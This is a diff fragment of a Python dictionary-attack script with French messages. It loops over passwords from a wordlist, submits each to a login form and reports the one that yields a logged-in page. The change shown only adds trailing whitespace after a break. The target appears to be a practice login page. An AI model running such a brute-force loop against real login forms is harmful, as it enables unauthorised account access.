@@ -16,6 +16,6 @@ with open("dictionnaire.txt", "r", encoding="utf-8") as f:
         html = opener.open(url, data=data).read().decode()
         if "You logged into a secure area!" in html:
             print("SUCCES -> Mot de passe trouve :", mdp)
-            break
+            break 
         else:
             print("Echec :", mdp)
